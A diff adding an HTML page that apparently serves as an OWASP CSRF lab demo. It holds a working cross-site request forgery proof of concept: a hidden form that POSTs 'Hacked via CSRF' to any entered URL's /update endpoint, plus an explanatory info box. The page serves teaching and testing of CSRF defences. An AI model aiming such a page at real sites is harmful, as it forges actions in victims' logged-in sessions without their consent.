@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OWASP CSRF Lab Demo</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 600px;
+            margin: 50px auto;
+            padding: 20px;
+            background-color: #f5f5f5;
+        }
+        .container {
+            background-color: white;
+            padding: 30px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-weight: bold;
+            color: #555;
+        }
+        input[type="url"] {
+            width: 100%;
+            padding: 10px;
+            border: 2px solid #ddd;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        input[type="url"]:focus {
+            outline: none;
+            border-color: #007bff;
+        }
+        button {
+            background-color: #007bff;
+            color: white;
+            padding: 12px 24px;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+        }
+        button:hover {
+            background-color: #0056b3;
+        }
+        .hidden-form {
+            display: none;
+        }
+        .info {
+            background-color: #e7f3ff;
+            border: 1px solid #b3d9ff;
+            border-radius: 4px;
+            padding: 15px;
+            margin-top: 20px;
+            font-size: 14px;
+            color: #0066cc;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>OWASP CSRF Lab Demo</h1>
+        
+        <div class="form-group">
+            <label for="targetUrl">OWASP CSRF Lab target:</label>
+            <input type="url" id="targetUrl" placeholder="https://example.com" required>
+        </div>
+        
+        <button onclick="submitCSRF()">Go</button>
+        
+        <!-- Hidden form for CSRF attack -->
+        <form id="hiddenForm" class="hidden-form" method="POST">
+            <input type="hidden" name="color" value="Hacked via CSRF">
+        </form>
+        
+        <div class="info">
+            <strong>How this works:</strong><br>
+            1. Enter a target URL (e.g., http://localhost:8080)<br>
+            2. Click "Go" to submit a hidden form to [target]/update<br>
+            3. This demonstrates a CSRF attack by sending a blind POST request. If the URL is known, user interaction is not required.  <br>
+            4. The target application should have CSRF protection to prevent this attack
+        </div>
+    </div>
+
+    <script>
+        async function submitCSRF() {
+            const targetUrl = document.getElementById('targetUrl').value.trim();
+            
+            if (!targetUrl) {
+                alert('Please enter a target URL');
+                return;
+            }
+            
+            // Append "/update" to the target URL if not already present
+            let actionUrl;
+            if (targetUrl.endsWith('/update')) {
+                actionUrl = targetUrl;
+            } else if (targetUrl.endsWith('/update/')) {
+                actionUrl = targetUrl.slice(0, -1); // Remove trailing slash
+            } else if (targetUrl.endsWith('/')) {
+                actionUrl = targetUrl + 'update';
+            } else {
+                actionUrl = targetUrl + '/update';
+            }
+            
+            // CSRF attack with HttpOnly cookies - form submission in background tab
+            const hiddenForm = document.getElementById('hiddenForm');
+            hiddenForm.action = actionUrl;
+            hiddenForm.target = '_blank';
+            hiddenForm.submit();
+            
+            // Focus back to the current window
+            window.focus();
+        }
+    </script>
+</body>
+</html>
